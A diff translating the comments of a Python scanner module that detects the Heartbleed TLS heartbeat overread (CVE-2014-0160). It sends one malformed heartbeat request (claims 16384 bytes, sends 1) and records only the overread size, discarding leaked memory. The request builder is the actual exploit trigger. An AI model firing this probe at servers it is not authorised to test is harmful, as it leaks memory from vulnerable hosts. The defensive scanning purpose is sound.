@@ -1,22 +1,22 @@
-"""[SAFETY: active-probe] tls-heartbeat-overread — deteksi dini kebocoran
-memori kelas Heartbleed (CVE-2014-0160) secara NON-DESTRUKTIF.
+"""[SAFETY: active-probe] tls-heartbeat-overread: early, NON-DESTRUCTIVE
+detection of a Heartbleed-class memory leak (CVE-2014-0160).
 
-Prinsip (jawaban atas "apakah ada cara selain destruktif?"): ada —
-overread protokol. Server yang rentan membalas heartbeat request dengan
-payload JAUH lebih panjang dari yang diminta = memori proses ikut
-terbaca. Deteksinya satu probe, tanpa crash, tanpa perubahan state.
+Principle (the answer to "is there a way other than a destructive one?"):
+yes, a protocol overread. A vulnerable server answers a heartbeat request
+with a payload FAR longer than requested = process memory is read along
+with it. Detection takes one probe, no crash, no state change.
 
-Disiplin bukti (penting):
-  - yang dicatat HANYA fakta "overread N byte" — ISI memori yang bocor
-    TIDAK disimpan, TIDAK dicetak, tidak masuk findings (zero data
-    retention terhadap konten yang bocor);
-  - satu probe per run; tanpa retry;
-  - bukan alat ekstraksi — berhenti di verdict.
+Evidence discipline (important):
+  - ONLY the fact "overread N bytes" is recorded: the leaked memory CONTENT
+    is NOT kept, NOT printed, and does not go into findings (zero data
+    retention for leaked content);
+  - one probe per run; no retries;
+  - not an extraction tool: it stops at the verdict.
 
-Kelas tercakup: TLS heartbeat overread (TLS 1.0-1.2 + OpenSSL heartbeat
-extension; TLS 1.3 tidak memakai heartbeat). Kelas memory-corruption
-(overflow/UAF) memang TIDAK tercakup di sini — deteksinya crash-based
-(fuzzing) = disruptif, dan tetap di HOLD sesuai katalog.
+Covered class: TLS heartbeat overread (TLS 1.0-1.2 + the OpenSSL heartbeat
+extension; TLS 1.3 does not use heartbeat). The memory-corruption class
+(overflow/UAF) is indeed NOT covered here: its detection is crash-based
+(fuzzing) = disruptive, and stays on HOLD per the catalogue.
 """
 from __future__ import annotations
 
@@ -40,20 +40,20 @@ MAX_HANDSHAKE_BYTES = 32_768
 
 
 def build_client_hello(host: str) -> bytes:
-    """ClientHello TLS 1.2 + heartbeat extension + SNI (handshake-only:
-    tanpa key exchange — cukup sampai ServerHelloDone utk probe)."""
+    """TLS 1.2 ClientHello + heartbeat extension + SNI (handshake only:
+    no key exchange; reaching ServerHelloDone is enough for the probe)."""
     sni = host.encode("ascii")
     sni_list = b"\x00" + struct.pack(">H", len(sni)) + sni
     sni_data = struct.pack(">H", len(sni_list)) + sni_list
     sni_ext = b"\x00\x00" + struct.pack(">H", len(sni_data)) + sni_data
     hb_ext = b"\x00\x0f" + struct.pack(">H", 1) + b"\x01"
     ext = sni_ext + hb_ext
-    # ECDHE modern + RSA legacy (server memilih; kita berhenti di
-    # ServerHelloDone — key exchange tidak dibutuhkan utk probe)
+    # modern ECDHE + legacy RSA (the server chooses; we stop at
+    # ServerHelloDone: the key exchange is not needed for the probe)
     ciphers = struct.pack(">H", 16) + bytes.fromhex(
         "c02fc030c013c014002f0035c009c00a")
     body = (b"\x03\x03"                       # client version TLS 1.2
-            + bytes(range(32))                # random (deterministik utk uji)
+            + bytes(range(32))                # random (deterministic for tests)
             + b"\x00"                         # session id len
             + ciphers
             + b"\x01\x00"                     # compression: null
@@ -63,8 +63,8 @@ def build_client_hello(host: str) -> bytes:
 
 
 def build_heartbeat_request() -> bytes:
-    """Heartbeat request: klaim 16384 byte, kirim 1 byte. Persis satu
-    probe — jangan diulang ke target yang sama dalam satu run."""
+    """Heartbeat request: claims 16384 bytes, sends 1 byte. Exactly one
+    probe: do not repeat it against the same target within a run."""
     msg = b"\x01" + struct.pack(">H", 16384) + b"A"
     return b"\x18\x03\x03" + struct.pack(">H", len(msg)) + msg
 
@@ -95,8 +95,8 @@ def read_tls_record(sock: socket.socket, buf: bytearray) -> tuple[int, bytes] | 
 
 
 def handshake_until_done(sock: socket.socket, host: str) -> bool:
-    """Kirim ClientHello, baca record sampai ServerHelloDone. Return
-    False bila koneksi/protokol gagal (fail-closed)."""
+    """Send the ClientHello, read records until ServerHelloDone. Returns
+    False when the connection/protocol fails (fail-closed)."""
     buf = bytearray()
     sock.sendall(build_client_hello(host))
     total = 0
@@ -115,8 +115,8 @@ def handshake_until_done(sock: socket.socket, host: str) -> bool:
 
 
 def probe_heartbeat(sock: socket.socket) -> dict:
-    """Satu heartbeat request. Overread terdeteksi bila payload respons
-    > 1 byte yang dikirim. Konten payload TIDAK disimpan."""
+    """One heartbeat request. An overread is detected when the response
+    payload is > the 1 byte that was sent. The payload content is NOT kept."""
     buf = bytearray()
     sock.sendall(build_heartbeat_request())
     sock.settimeout(5.0)
@@ -124,41 +124,41 @@ def probe_heartbeat(sock: socket.socket) -> dict:
         rec = read_tls_record(sock, buf)
         if rec is None:
             return {"vulnerable": False, "overread_len": 0,
-                    "detail": "tidak ada respons heartbeat (tidak rentan "
-                              "atau tidak mendukung)"}
+                    "detail": "no heartbeat response (not vulnerable "
+                              "or not supported)"}
         rtype, payload = rec
         if rtype == TLS_CONTENT_HEARTBEAT and len(payload) >= 3:
             actual = len(payload) - 3  # type(1) + length(2)
-            # aturan deteksi: kita mengirim 1 byte; server yang rentan
-            # membalas JAUH lebih banyak (membaca memori proses)
+            # detection rule: we send 1 byte; a vulnerable server
+            # answers with FAR more (reading process memory)
             if actual > 1:
                 overread = actual - 1
-                # zero data retention: payload dibuang, hanya ukurannya
+                # zero data retention: the payload is dropped, only its size is kept
                 return {"vulnerable": True, "overread_len": overread,
-                        "detail": f"klaim 1 byte, server membalas "
-                                  f"{actual} byte — memori proses "
-                                  "ikut terbaca (TIDAK disimpan di "
-                                  "bukti)"}
+                        "detail": f"claimed 1 byte, the server answered "
+                                  f"{actual} bytes: process memory "
+                                  "is read along (NOT kept in the "
+                                  "evidence)"}
             return {"vulnerable": False, "overread_len": 0,
-                    "detail": f"payload {actual} byte = sesuai permintaan "
-                              "(tidak rentan)"}
+                    "detail": f"payload {actual} bytes = as requested "
+                              "(not vulnerable)"}
         if rtype == TLS_CONTENT_ALERT:
             return {"vulnerable": False, "overread_len": 0,
-                    "detail": "alert dari server (tidak rentan)"}
+                    "detail": "alert from the server (not vulnerable)"}
 
 
 def check(url: str, timeout: float = 10.0, port: int = 443) -> dict:
     host = urllib.parse.urlparse(
         url if "://" in url else f"https://{url}").hostname
     if not host:
-        return {"error": "host tidak valid"}
+        return {"error": "invalid host"}
     try:
         with socket.create_connection((host, port), timeout=timeout) as sock:
             sock.settimeout(timeout)
             if not handshake_until_done(sock, host):
-                return {"error": "handshake tidak selesai (bukan TLS 1.2 "
-                                 "heartbeat-capable / diblok) — tanpa "
-                                 "klaim"}
+                return {"error": "handshake did not complete (not TLS 1.2 "
+                                 "heartbeat-capable / blocked): no "
+                                 "claim"}
             res = probe_heartbeat(sock)
             res["port"] = port
             return res
@@ -170,10 +170,10 @@ def audit(url: str, result: dict) -> tuple[list[dict], dict]:
     if result.get("error"):
         rows = [make_finding(
             tool="tls-heartbeat-overread",
-            title=f"Heartbeat overread check on {url} — tidak dapat dinilai",
+            title=f"Heartbeat overread check on {url}: cannot be judged",
             severity="info",
-            description=(f"{result['error']} — deteksi tidak dijalankan "
-                         "(tanpa klaim, fail-closed)."),
+            description=(f"{result['error']}: detection not run "
+                         "(no claim, fail-closed)."),
             target_url=url,
             evidence_kind="request-response", finding_class="posture",
             confidence=1.0, status="unconfirmed", verdict=1,
@@ -186,25 +186,25 @@ def audit(url: str, result: dict) -> tuple[list[dict], dict]:
                   f"port {result.get('port', 443)} "
                   f"(+{result['overread_len']} byte) [CVE-2014-0160]",
             severity="high",
-            description=f"Heartbeat request mengirim 1 byte tapi "
-                        f"dibalas {1 + result['overread_len']} byte — memori "
-                        "proses server ikut terbaca (kelas Heartbleed, "
+            description=f"The heartbeat request sent 1 byte but "
+                        f"got {1 + result['overread_len']} bytes back: server process "
+                        "memory is read along (the Heartbleed class, "
                         "CVE-2014-0160, CWE-125: OpenSSL 1.0.1-1.0.1f, "
-                        "dipatch sejak April 2014). Deteksi NON-DESTRUKTIF "
-                        "satu probe; isi memori yang bocor TIDAK disimpan "
-                        "di bukti (zero data retention). Konteks 2026: "
-                        "temuan ini kini paling valid di perangkat "
-                        "legacy/IoT/embedded dan server internal yang "
-                        "tidak pernah diperbarui — bukan stack modern.",
-            recommendation="Perbarui OpenSSL ke >=1.0.1g (rilis April "
-                           "2014) atau versi bercadangan terkini, rotasi "
-                           "kunci + sertifikat, invalidasi seluruh sesi. "
-                           "Referensi: nvd.nist.gov/vuln/detail/"
+                        "patched since April 2014). NON-DESTRUCTIVE detection, "
+                        "one probe; the leaked memory content is NOT kept "
+                        "in the evidence (zero data retention). 2026 context: "
+                        "this finding is now most valid on "
+                        "legacy/IoT/embedded devices and internal servers that "
+                        "were never updated, not on modern stacks.",
+            recommendation="Update OpenSSL to >=1.0.1g (released April "
+                           "2014) or the latest supported version, rotate "
+                           "keys + certificates, invalidate every session. "
+                           "Reference: nvd.nist.gov/vuln/detail/"
                            "CVE-2014-0160.",
             cwe="CWE-125",
             target_url=url,
-            response=f"overread {result['overread_len']} byte "
-                     f"(isi tidak disimpan)",
+            response=f"overread {result['overread_len']} bytes "
+                     f"(content not kept)",
             evidence_kind="request-response", finding_class="weakness",
             confidence=1.0, status="confirmed", verdict=3,
             extra={"category": "MEMORY-DISCLOSURE",
@@ -219,13 +219,13 @@ def audit(url: str, result: dict) -> tuple[list[dict], dict]:
         tool="tls-heartbeat-overread",
         title=f"No heartbeat overread on {url}",
         severity="info",
-        description=f"Heartbeat probe selesai: {result.get('detail')} "
-                    "(AMAN/inventaris).",
+        description=f"Heartbeat probe finished: {result.get('detail')} "
+                    "(CLEAR/inventory).",
         target_url=url,
         response=result.get("detail", "")[:200],
         evidence_kind="request-response", finding_class="posture",
         confidence=1.0, status="confirmed", verdict=0,
-        extra={"category": "AMAN", "safety_class": "active-probe"})]
+        extra={"category": "CLEAR", "safety_class": "active-probe"})]
     return rows, {"url": url, "vulnerable": False}
 
 
@@ -233,11 +233,11 @@ def main() -> int:
     ap = argparse.ArgumentParser(description=__doc__.splitlines()[0])
     ap.add_argument("--url", required=True, help="https://host[:port]")
     ap.add_argument("--port", type=int, default=443,
-                    help="port layanan TLS (refined: 8443/993/465/995 — "
-                         "perangkat legacy/IoT sering di port non-443)")
+                    help="TLS service port (refined: 8443/993/465/995: "
+                         "legacy/IoT devices often use non-443 ports)")
     ap.add_argument("--out", default="heartbeat_findings.json")
     args = ap.parse_args()
-    _ = user_agent()  # konsistensi UA guard lintas skill
+    _ = user_agent()  # UA guard consistency across skills
     result = check(args.url, port=args.port)
     rows, meta = audit(args.url, result)
     write_findings(args.out, rows,
